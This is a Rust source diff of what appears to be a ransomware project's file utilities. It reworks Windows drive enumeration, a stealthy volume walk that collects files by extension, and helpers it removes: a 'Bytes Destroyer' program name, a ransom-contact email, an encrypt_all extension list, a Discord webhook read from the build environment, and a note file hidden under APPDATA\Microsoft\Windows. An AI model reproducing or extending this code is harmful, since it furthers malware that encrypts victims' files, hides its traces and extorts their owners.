@@ -1,26 +1,14 @@
-use rand::RngExt;
-use std::{
-    path::{Path, PathBuf},
-    time::{Duration, Instant},
-};
-use sysinfo::Disks;
-use walkdir::WalkDir;
 
+use std::{ path::{Path, PathBuf}};
+use sysinfo::Disks;
 use std::ffi::OsStr;
 use std::os::windows::ffi::OsStrExt;
 use windows::Win32::Storage::FileSystem::*;
-use windows::{Win32::Foundation::INVALID_HANDLE_VALUE, core::PCWSTR};
+use windows::{core::PCWSTR};
 
-pub fn validate_file(file: &Path) -> bool {
-    if !file.exists() {
-        return false;
-    }
-
-    if !file.is_file() {
-        return false;
-    }
-
-    std::fs::File::open(file).is_ok()
+fn wide_to_string(buf: &[u16]) -> String {
+    let len = buf.iter().position(|&c| c == 0).unwrap_or(buf.len());
+    String::from_utf16_lossy(&buf[..len])
 }
 
 pub fn drive_roots() -> Vec<PathBuf> {
@@ -114,51 +102,6 @@ pub fn extract_files_stealthy(ext: Vec<String>, root: &Path) -> Vec<PathBuf> {
     targets
 }
 
-pub fn walk_volume(root: &Path, ext: Vec<String>) -> Vec<PathBuf> {
-    use std::collections::VecDeque;
-
-    let mut found = Vec::new();
-    let mut queue: VecDeque<PathBuf> = VecDeque::new();
-    queue.push_back(root.to_path_buf());
-
-    while let Some(dir) = queue.pop_front() {
-        if is_excluded_dir(&dir) {
-            continue;
-        }
-
-        // Collect matching files in this directory.
-        found.extend(extract_files_stealthy(ext.clone(), &dir));
-
-        // Enqueue immediate subdirectories.
-        for sub in subdirs(&dir) {
-            queue.push_back(sub);
-        }
-
-        // std::thread::sleep(Duration::from_millis(15));
-    }
-
-    found
-}
-
-pub fn program_name() -> &'static str {
-    match option_env!("NAME") {
-        Some(v) => v,
-        None => "Bytes Destroyer",
-    }
-}
-
-pub fn contact_email() -> &'static str {
-    match option_env!("EMAIL") {
-        Some(v) => v,
-        None => "example@example.com",
-    }
-}
-
-fn wide_to_string(buf: &[u16]) -> String {
-    let len = buf.iter().position(|&c| c == 0).unwrap_or(buf.len());
-    String::from_utf16_lossy(&buf[..len])
-}
-
 fn subdirs(parent: &Path) -> Vec<PathBuf> {
     let mut dirs = Vec::new();
     let pattern = parent.join("*");
@@ -193,49 +136,28 @@ fn subdirs(parent: &Path) -> Vec<PathBuf> {
     dirs
 }
 
-pub fn get_file_extension(file: &Path) -> String {
-    let Some(ext) = file.extension().and_then(|e| e.to_str()) else {
-        return "".to_string();
-    };
 
-    return format!(".{}", ext.to_lowercase());
-}
+pub fn walk_volume(root: &Path, ext: Vec<String>) -> Vec<PathBuf> {
+    use std::collections::VecDeque;
 
-pub fn encrypt_all() -> Vec<String> {
-    vec![".txt", ".log", ".csv"].into_iter().map(String::from).collect()
-}
+    let mut found = Vec::new();
+    let mut queue: VecDeque<PathBuf> = VecDeque::new();
+    queue.push_back(root.to_path_buf());
 
-// pub fn white_list() -> Vec<String> {
-//     vec!["*.docx", "*.xlsx", "*.pdf", "*.sql", "*.jpg", "*.png", "*.txt", ".log",].into_iter().map(String::from).collect()
-// }
+    while let Some(dir) = queue.pop_front() {
+        if is_excluded_dir(&dir) {
+            continue;
+        }
 
-pub fn white_list() -> Vec<String> {
-    vec!["*.audit"].into_iter().map(String::from).collect()
-}
+        // Collect matching files in this directory.
+        found.extend(extract_files_stealthy(ext.clone(), &dir));
 
-pub fn webhook_url() -> String {
-    option_env!("DISCORD_WEBHOOK").unwrap_or("").to_string()
-}
+        // Enqueue immediate subdirectories.
+        for sub in subdirs(&dir) {
+            queue.push_back(sub);
+        }
 
-pub fn file_size(file: &Path) -> u64 {
-    let metadata = std::fs::metadata(&file);
-    let file_size_mb = metadata.map(|m| m.len() / (1024 * 1024)).unwrap_or(0);
-
-    file_size_mb
-}
-
-pub fn fallback_file() -> Option<PathBuf> {
-    let appdata = std::env::var("APPDATA").ok()?;
-    let program_name = program_name();
-    Some(
-        PathBuf::from(appdata)
-            .join("Microsoft")
-            .join("Windows")
-            .join(format!("{}.txt", program_name)),
-    )
-}
-
-pub fn random_hex(len: usize) -> String {
-    let mut rng = rand::rng();
-    (0..len).map(|_| format!("{:02x}", rng.random::<u8>())).collect()
+        // std::thread::sleep(Duration::from_millis(15));
+    }
+    found
 }
